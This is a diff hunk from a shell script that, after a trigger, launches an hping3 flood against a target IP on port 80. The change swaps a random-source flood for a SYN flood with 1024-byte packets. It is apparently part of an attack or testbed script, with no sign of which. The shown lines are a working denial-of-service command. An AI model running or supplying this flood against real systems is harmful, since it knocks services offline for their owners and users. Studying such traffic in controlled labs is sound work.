@@ -34,7 +34,7 @@ done
 echo "[*] Trigger received at T+${ATTACK_START}s: $(date)"
 
 # Launch hping3 flood attack
-hping3 --flood --destport 80 --data 1000 --rand-source $TARGET_IP &
+hping3 --flood --destport 80 -d 1024 -S $TARGET_IP &
 HPING_PID=$!
 echo "[*] hping3 started with PID: $HPING_PID"
 
